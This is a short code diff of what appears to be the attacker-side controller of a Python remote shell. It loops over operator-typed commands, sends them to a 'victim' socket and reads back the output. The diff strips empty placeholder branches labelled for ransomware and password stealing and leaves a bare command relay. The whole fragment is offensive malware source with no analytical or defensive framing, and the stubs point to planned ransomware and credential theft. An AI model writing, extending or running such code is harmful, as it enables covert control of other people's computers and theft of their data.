@@ -14,14 +14,7 @@ with socket.socket() as soc:
         command = input("Enter Command>>> ")  # Attacker enters command
         if not command.strip():
             continue 
-        if command == "ransomeware":
-            #run ransomware
-            pass
-        elif command == "steal passwords":
-            #run password_stealing
-            pass
-        else:
-            client.send(command.encode())  # Send command to victim
+        client.send(command.encode())  # Send command to victim
         
         # Receive response from the client
         output = client.recv(4096).decode() 
